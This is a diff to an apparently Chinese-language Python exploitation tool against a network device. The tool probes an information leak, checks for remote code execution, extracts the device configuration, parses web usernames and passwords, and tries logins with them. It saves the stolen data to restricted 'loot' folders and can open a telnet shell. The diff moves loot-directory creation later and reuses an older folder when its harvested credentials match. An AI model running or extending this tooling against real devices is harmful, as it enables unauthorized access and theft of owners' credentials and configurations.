@@ -249,6 +249,59 @@ def write_private(path, data):
     path.chmod(0o600)
 
 
+def read_loot_identity(folder):
+    try:
+        report = json.loads((folder / "report.json").read_text(encoding="utf-8"))
+    except (OSError, ValueError):
+        report = {}
+    accounts = report.get("findings", {}).get("config", {}).get("accounts", {}) or {}
+    user = accounts.get("WebUsername", "")
+    password = accounts.get("WebPassword", "")
+    if user and password:
+        return user, password
+    try:
+        lines = (folder / "credentials.txt").read_text(encoding="utf-8").splitlines()
+    except OSError:
+        return None
+    values = {}
+    for line in lines:
+        for separator in ("：", ":"):
+            if separator in line:
+                label, value = line.split(separator, 1)
+                values[label.strip()] = value.strip()
+                break
+    user = values.get("用户账号") or values.get("WebUsername") or ""
+    password = values.get("用户密码") or values.get("WebPassword") or ""
+    if user and password:
+        return user, password
+    return None
+
+
+def find_reusable_loot(loot_root, slug, identity):
+    if not identity or not loot_root.is_dir():
+        return None
+    matches = []
+    for folder in loot_root.glob("%s-*" % slug):
+        if folder.is_dir() and read_loot_identity(folder) == identity:
+            matches.append(folder)
+    if not matches:
+        return None
+    return max(matches, key=lambda folder: (folder.stat().st_mtime, folder.name))
+
+
+def make_loot_dir(loot_root, slug, stamp):
+    loot_root.mkdir(parents=True, exist_ok=True)
+    loot_root.chmod(0o700)
+    folder = loot_root / ("%s-%s" % (slug, stamp))
+    index = 2
+    while folder.exists():
+        folder = loot_root / ("%s-%s-%d" % (slug, stamp, index))
+        index += 1
+    folder.mkdir()
+    folder.chmod(0o700)
+    return folder
+
+
 def telnet_shell(host, password, key):
     env = os.environ.copy()
     env["TARGET_PASS"] = password
@@ -338,11 +391,8 @@ def main():
     if interactive and web_user and not web_password:
         web_password = ask_secret("网页密码：")
 
-    stamp = datetime.now().strftime("%Y%m%d-%H%M%S")
+    loot_root = Path(args.loot).expanduser()
     slug = re.sub(r"[^A-Za-z0-9_.-]+", "_", host)
-    loot_dir = Path(args.loot).expanduser() / ("%s-%s" % (slug, stamp))
-    loot_dir.mkdir(parents=True, exist_ok=False)
-    loot_dir.chmod(0o700)
 
     report = {
         "target": base,
@@ -362,7 +412,6 @@ def main():
             info = None
     if info:
         report["findings"]["info_leak"] = {"vulnerable": True, "data": info}
-        write_private(loot_dir / "web_config.json", json.dumps(info, ensure_ascii=False, indent=2) + "\n")
         print("[+] 信息泄露：%s %s %s" % (info.get("modeName", "?"), info.get("SoftwareVersion", "?"), info.get("operatorsname", "?")))
     else:
         report["findings"]["info_leak"] = {"vulnerable": False, "status": status, "body": body[:500]}
@@ -392,12 +441,12 @@ def main():
     print("[+] telnet：开放" if telnet_open else "[-] telnet：关闭")
 
     accounts = {}
+    raw_config = b""
+    config_output = ""
     if rce_ok:
         raw_config, config_output = extract_config(base, args.timeout)
         if raw_config:
             accounts = parse_accounts(raw_config)
-            write_private(loot_dir / "property.conf", raw_config)
-            write_private(loot_dir / "property.conf.b64", base64.b64encode(raw_config))
             report["findings"]["config"] = {
                 "extracted": True,
                 "accounts": accounts,
@@ -415,6 +464,7 @@ def main():
     args.web_password = web_password
 
     login_result = None
+    login_pair = None
     candidates = login_candidates(args, accounts)
     for username, password, source in candidates:
         result = web_login(base, username, password, args.timeout)
@@ -422,6 +472,7 @@ def main():
         result["source"] = source
         login_result = result
         if result.get("success"):
+            login_pair = (username, password)
             print("[+] 网页登录：%s" % username)
             break
     if login_result is None:
@@ -431,6 +482,27 @@ def main():
         report["findings"]["web_login"] = login_result
         if not login_result.get("success"):
             print("[-] 网页登录：失败")
+
+    identity = login_pair
+    if not identity:
+        candidate = (accounts.get("WebUsername", ""), accounts.get("WebPassword", ""))
+        if all(candidate):
+            identity = candidate
+    if not identity:
+        candidate = (web_user, web_password)
+        if all(candidate):
+            identity = candidate
+    loot_dir = find_reusable_loot(loot_root, slug, identity)
+    if loot_dir:
+        print("[+] 复用输出目录：%s" % loot_dir)
+    else:
+        loot_dir = make_loot_dir(loot_root, slug, datetime.now().strftime("%Y%m%d-%H%M%S"))
+        print("[+] 输出目录：%s" % loot_dir)
+    if info:
+        write_private(loot_dir / "web_config.json", json.dumps(info, ensure_ascii=False, indent=2) + "\n")
+    if raw_config:
+        write_private(loot_dir / "property.conf", raw_config)
+        write_private(loot_dir / "property.conf.b64", base64.b64encode(raw_config))
 
     if accounts:
         lines = ["%s：%s" % (ACCOUNT_LABELS.get(field, field), accounts.get(field, "")) for field in ACCOUNT_FIELDS]
@@ -451,7 +523,6 @@ def main():
     ]
     write_private(loot_dir / "findings.txt", "\n".join(summary) + "\n")
     write_private(loot_dir / "report.json", json.dumps(report, ensure_ascii=False, indent=2) + "\n")
-    print("[+] 输出目录：%s" % loot_dir)
 
     interactive_shell = args.shell if args.shell is not None else sys.stdin.isatty()
     if not interactive_shell:
